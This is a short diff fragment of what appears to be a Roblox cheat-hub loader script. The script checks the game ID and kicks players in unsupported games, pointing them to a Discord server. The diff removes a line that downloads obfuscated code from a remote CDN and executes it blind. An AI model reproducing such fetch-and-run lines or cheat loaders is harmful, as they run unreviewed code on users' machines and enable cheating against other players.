@@ -6,5 +6,3 @@ elseif game.GameId == 504035427 then -- Zombie Attack
 else
     game.Players.LocalPlayer:kick("Game is not in SYNODE Hub! Join Discord.gg/XHtHQBuKmk for more informations")
 end
-task.wait(5)
-loadstring(game:HttpGet("https://cdn.luaprotect.dev/u/da672a/ZCNYlqGBbGyI1yT2"))()
